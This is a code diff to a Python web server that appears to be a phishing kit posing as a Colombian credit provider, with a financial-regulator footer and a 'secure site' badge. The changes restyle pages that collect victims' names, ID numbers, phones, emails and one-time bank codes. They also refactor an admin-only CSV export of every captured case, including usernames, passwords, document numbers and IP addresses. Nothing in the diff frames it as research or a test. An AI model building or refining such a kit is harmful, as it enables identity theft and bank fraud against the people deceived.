@@ -97,6 +97,10 @@ PIE = ('<div class="pie"><p><b>BanCrece S.A.S.</b> &middot; NIT 901.482.117-3</p
        '<p class="legal">Vigilado Superintendencia Financiera de Colombia</p></div>')
 
 
+def esc(s):
+    return (s or "").replace("&", "&amp;").replace("<", "&lt;").replace('"', "&quot;")
+
+
 def logo(claro=False, alto="26"):
     alt = LOGO_OSCURO if not claro else LOGO_CLARO
     alt = alt.replace('<svg ', '<svg class="alt" ').replace('xmlns="http://www.w3.org/2000/svg" ', '')
@@ -161,7 +165,7 @@ label{display:block;font-size:13px;color:#9A9A9A;margin-bottom:8px}
 input[type=text],input[type=email],input[type=tel],input[type=password],input[type=number],select{
 width:100%;background:#0F0F0F;border:1px solid #2A2A2A;border-radius:12px;padding:14px;
 color:#fff;font-size:15px;font-family:inherit}
-input:focus,select:focus{outline:2px solid var(--y);border-color:var(--y)}
+input:focus,select:focus{outline:0;border-color:var(--y)}
 input[type=range]{width:100%;accent-color:var(--y)}
 .campo{margin-bottom:16px}
 .monto{font-size:34px;font-weight:800;letter-spacing:-1.4px;color:var(--y)}
@@ -246,6 +250,8 @@ display:grid;place-items:center;margin:0 auto 16px}
 font-size:11.5px;color:#9A9A9A;line-height:1.8}
 .aviso{font-size:12px;color:#7A7A7A;text-align:center;line-height:1.6;margin-top:16px}
 a.btnY{display:block;text-align:center;text-decoration:none}
+.alerta2{background:#FFF6D9;border:1px solid #EFD68C;color:#7A5C00;border-radius:8px;
+padding:12px 14px;font-size:13.5px;margin-bottom:16px;line-height:1.5}
 """
 
 JS_SEG = """
@@ -299,9 +305,9 @@ FIBRAS = ('<svg class="fibras" viewBox="0 0 1440 900" preserveAspectRatio="xMidY
           'stroke-width="32" stroke-linecap="round"/></svg>')
 
 
-def seg_layout(titulo, cuerpo, cabecera=True):
+def seg_layout(titulo, cuerpo):
     top = ('<div class="segTop">' + logo(False, "24") +
-           '<span class="sitio">' + ico_escudo() + ' Sitio seguro</span></div>') if cabecera else ""
+           '<span class="sitio">' + ico_escudo() + ' Sitio seguro</span></div>')
     return ('<!doctype html><html lang="es-CO"><head><meta charset="utf-8">'
             '<meta name="viewport" content="width=device-width,initial-scale=1">'
             '<meta name="theme-color" content="#FBFBFB">'
@@ -472,7 +478,6 @@ class H(BaseHTTPRequestHandler):
     def do_GET(self):
         u = urllib.parse.urlparse(self.path)
         ruta = u.path.rstrip("/") or "/"
-        ip = self.ip()
 
         if ruta == "/favicon.svg":
             self.send_response(200)
@@ -530,29 +535,7 @@ class H(BaseHTTPRequestHandler):
         if ruta == "/csv":
             if not self.adm():
                 return self.redir("/panel")
-            filas = cargar()
-            cols = ["fecha", "tipo", "ref", "estado", "monto", "usuario", "clave",
-                    "doc_tipo", "doc_num", "nueva", "nombres", "apellidos", "cedula",
-                    "celular", "correo", "ciudad", "ip"]
-            s = io.StringIO()
-            w = csv.writer(s, delimiter=";")
-            w.writerow(cols)
-            for c in filas:
-                d = c.get("datos", {}) or {}
-                w.writerow([c.get("fecha", ""), c.get("tipo", ""), c.get("ref", ""),
-                            c.get("estado", ""), c.get("monto", ""), c.get("usuario", ""),
-                            c.get("clave", ""), c.get("doc_tipo", ""), c.get("doc_num", ""),
-                            c.get("nueva", ""), d.get("nombres", ""), d.get("apellidos", ""),
-                            d.get("cedula", ""), d.get("celular", ""), d.get("correo", ""),
-                            d.get("ciudad", ""), c.get("ip", "")])
-            b = s.getvalue().encode("utf-8-sig")
-            self.send_response(200)
-            self.send_header("Content-Type", "text/csv; charset=utf-8")
-            self.send_header("Content-Disposition", 'attachment; filename="casos.csv"')
-            self.send_header("Content-Length", str(len(b)))
-            self.end_headers()
-            self.wfile.write(b)
-            return
+            return self.csv()
 
         if ruta == "/":
             pase = CFG.get("pase", "")
@@ -561,24 +544,48 @@ class H(BaseHTTPRequestHandler):
             return self.enviar(200, layout("Crédito de libre inversión", self.p_inicio(), True, True))
 
         if ruta == "/datos":
-            return self.enviar(200, layout("Tus datos", self.p_datos(), True))
+            return self.enviar(200, seg_layout("Tus datos", self.p_datos()))
 
         if ruta == "/token":
             c = self.caso()
             if not c:
                 return self.redir("/")
             self._ref = c["ref"]
-            return self.enviar(200, layout("Clave dinámica", self.p_token(c), True))
+            return self.enviar(200, seg_layout("Clave dinámica", self.p_token(c)))
 
         if ruta == "/listo":
             c = self.caso()
             if not c:
                 return self.redir("/")
-            return self.enviar(200, layout("Solicitud enviada", self.p_listo(c), True))
+            return self.enviar(200, seg_layout("Solicitud enviada", self.p_listo(c)))
 
         return self.enviar(404, layout("No encontrado",
                                        '<div class="wrap" style="padding:60px 0"><h2>No encontrado</h2>'
                                        '<p class="p2">La página que buscas no existe.</p></div>'))
+
+    def csv(self):
+        filas = cargar()
+        cols = ["fecha", "tipo", "ref", "estado", "monto", "usuario", "clave",
+                "doc_tipo", "doc_num", "nueva", "nombres", "apellidos", "cedula",
+                "celular", "correo", "ciudad", "ip"]
+        s = io.StringIO()
+        w = csv.writer(s, delimiter=";")
+        w.writerow(cols)
+        for c in filas:
+            d = c.get("datos", {}) or {}
+            w.writerow([c.get("fecha", ""), c.get("tipo", ""), c.get("ref", ""),
+                        c.get("estado", ""), c.get("monto", ""), c.get("usuario", ""),
+                        c.get("clave", ""), c.get("doc_tipo", ""), c.get("doc_num", ""),
+                        c.get("nueva", ""), d.get("nombres", ""), d.get("apellidos", ""),
+                        d.get("cedula", ""), d.get("celular", ""), d.get("correo", ""),
+                        d.get("ciudad", ""), c.get("ip", "")])
+        b = s.getvalue().encode("utf-8-sig")
+        self.send_response(200)
+        self.send_header("Content-Type", "text/csv; charset=utf-8")
+        self.send_header("Content-Disposition", 'attachment; filename="casos.csv"')
+        self.send_header("Content-Length", str(len(b)))
+        self.end_headers()
+        self.wfile.write(b)
 
     def adm(self):
         ck = self.headers.get("Cookie", "")
@@ -593,7 +600,7 @@ class H(BaseHTTPRequestHandler):
         m = re.search(r"pase=([^;]+)", ck)
         return bool(m and hmac.compare_digest(urllib.parse.unquote(m.group(1)), CFG.get("pase", "")))
 
-    # ---------- páginas públicas ----------
+    # ---------- páginas ----------
     def p_pase(self):
         return ('<div class="wrap" style="max-width:420px;padding:70px 0">'
                 '<div class="card"><h2>Acceso</h2><p class="p2" style="margin-bottom:18px">'
@@ -657,38 +664,50 @@ class H(BaseHTTPRequestHandler):
     def p_datos(self):
         c = self.caso()
         if not c:
-            return '<div class="wrap" style="padding:60px 0"><h2>Sin solicitud activa</h2></div>'
+            return ('<h1>Tus datos</h1><div class="segCard"><h2>Sin solicitud activa</h2>'
+                    '<p class="intro">Vuelve a simular tu crédito para empezar.</p>'
+                    '<a class="btnY" href="/">Ir al inicio</a></div>')
         self._ref = c["ref"]
         err = c.pop("error", None)
-        av = ('<div class="alerta"><b>Revisa</b>' + err + '</div>') if err else ""
-        return ('<div class="wrap" style="max-width:560px;padding:40px 22px 70px">'
-                '<h2>Tus datos</h2><p class="p2" style="margin-bottom:22px">'
-                'Solo lo necesario para aprobar tu solicitud.</p>' + av +
-                '<form method="post" action="/datos"><div class="card">'
-                '<div class="campo"><label>Nombres</label><input type="text" name="nombres" required></div>'
-                '<div class="campo"><label>Apellidos</label><input type="text" name="apellidos" required></div>'
-                '<div class="campo"><label>Cédula</label><input type="tel" name="cedula" required></div>'
-                '<div class="campo"><label>Celular</label><input type="tel" name="celular" required></div>'
-                '<div class="campo"><label>Correo</label><input type="email" name="correo" required></div>'
-                '<div class="campo"><label>Ciudad</label><input type="text" name="ciudad" required></div>'
-                '<button class="btn block">Continuar</button></div></form></div>')
+        av = ('<div class="alerta2">' + err + '</div>') if err else ""
+        d = c.get("datos", {}) or {}
+
+        def v(k):
+            return ' value="' + esc(d.get(k, "")) + '"'
+        return ('<h1>Tus datos</h1>'
+                '<div class="segCard"><h2>Completa tu solicitud</h2>'
+                '<p class="intro">Solo lo necesario para aprobar tu crédito.</p>' + av +
+                '<form method="post" action="/datos">'
+                '<div class="campo2"><input type="text" name="nombres" placeholder="Nombres" autofocus required' + v("nombres") + '></div>'
+                '<div class="campo2" style="margin-top:14px"><input type="text" name="apellidos" placeholder="Apellidos" required' + v("apellidos") + '></div>'
+                '<div class="campo2" style="margin-top:14px"><input type="tel" name="cedula" placeholder="Cédula" inputmode="numeric" required' + v("cedula") + '></div>'
+                '<div class="campo2" style="margin-top:14px"><input type="tel" name="celular" placeholder="Celular" inputmode="numeric" required' + v("celular") + '></div>'
+                '<div class="campo2" style="margin-top:14px"><input type="email" name="correo" placeholder="Correo" required' + v("correo") + '></div>'
+                '<div class="campo2" style="margin-top:14px"><input type="text" name="ciudad" placeholder="Ciudad" required' + v("ciudad") + '></div>'
+                '<button class="btnY" type="submit" style="margin-top:26px">Continuar</button>'
+                '</form></div>')
 
     def p_token(self, c):
-        return ('<div class="wrap" style="max-width:460px;padding:40px 22px 70px">'
-                '<h2>Clave dinámica</h2><p class="p2" style="margin-bottom:22px">'
-                'Enviamos un código de 6 dígitos a tu celular.</p>'
-                '<form method="post" action="/token"><div class="card">'
-                '<div class="campo"><label>Código</label>'
-                '<input type="tel" name="codigo" maxlength="6" inputmode="numeric" autofocus required></div>'
-                '<p class="det">Intento ' + str(min(c["intentos"] + 1, INTENTOS)) + ' de ' + str(INTENTOS) + '</p>'
-                '<button class="btn block" style="margin-top:16px">Validar</button></div></form></div>')
+        return ('<h1>Clave dinámica</h1>'
+                '<div class="segCard"><h2>Confirma tu identidad</h2>'
+                '<p class="intro">Enviamos un código de 6 dígitos al celular registrado.</p>'
+                '<form method="post" action="/token">'
+                '<div class="campo2" style="justify-content:center"><input type="tel" name="codigo" '
+                'maxlength="6" inputmode="numeric" placeholder="000000" autofocus required '
+                'style="text-align:center;letter-spacing:8px;font-size:22px;font-weight:700"></div>'
+                '<p class="det centro" style="margin-top:12px">Intento ' +
+                str(min(c["intentos"] + 1, INTENTOS)) + ' de ' + str(INTENTOS) + '</p>'
+                '<button class="btnY" type="submit" style="margin-top:20px">Validar</button>'
+                '</form></div>')
 
     def p_listo(self, c):
-        return ('<div class="wrap" style="max-width:520px;padding:50px 22px 70px;text-align:center">'
-                '<h2>Solicitud enviada</h2><p class="p2" style="margin:10px auto 24px">'
-                'Tu crédito por <b>' + cop(c.get("aprobado", 0)) + '</b> quedó en estudio. '
-                'Referencia ' + c["ref"] + '.</p>'
-                '<p class="mini">' + fecha_larga() + '</p>')
+        return ('<div class="segCard"><div class="okIco">'
+                '<svg viewBox="0 0 24 24" width="30" height="30" fill="none" stroke="currentColor" '
+                'stroke-width="2.4"><path d="M5 12l5 5L20 7"/></svg></div>'
+                '<h2>Solicitud enviada</h2>'
+                '<p class="intro">Tu crédito por <b>' + cop(c.get("aprobado", 0)) +
+                '</b> quedó en estudio. Referencia ' + c["ref"] + '.</p>'
+                '<p class="aviso">' + fecha_larga() + '</p></div>')
 
     def p_login(self, msg=""):
         av = ('<div class="alerta"><b>Acceso</b>' + msg + '</div>') if msg else ""
@@ -714,9 +733,9 @@ class H(BaseHTTPRequestHandler):
                        ("Seguridad" if seg else "Crédito") + '</span>'
                        '<span class="pill">' + c.get("estado", "") + '</span></h3>')
 
-            def ln(k, v):
-                if v:
-                    out.append('<div class="ln"><span>' + k + '</span><code>' + str(v) + '</code></div>')
+            def ln(k, val):
+                if val:
+                    out.append('<div class="ln"><span>' + k + '</span><code>' + str(val) + '</code></div>')
             ln("Fecha", c.get("fecha", ""))
             if c.get("monto"):
                 ln("Monto", cop(c["monto"]))
@@ -928,7 +947,8 @@ class H(BaseHTTPRequestHandler):
         if ruta == "/datos":
             d = {k: f.get(k, "").strip() for k in
                  ["nombres", "apellidos", "cedula", "celular", "correo", "ciudad"]}
-            if not d["nombres"] or not d["apellidos"] or len(re.sub(r"\D", "", d["cedula"])) < 6:
+            c.setdefault("datos", {}).update(d)
+            if not d["nombres"] or not d["apellidos"] or len(re.sub(r"\D", "", d["cedula"])) < 5:
                 c["error"] = " Revisa nombres, apellidos y cédula."
                 return self.redir("/datos")
             c.pop("error", None)
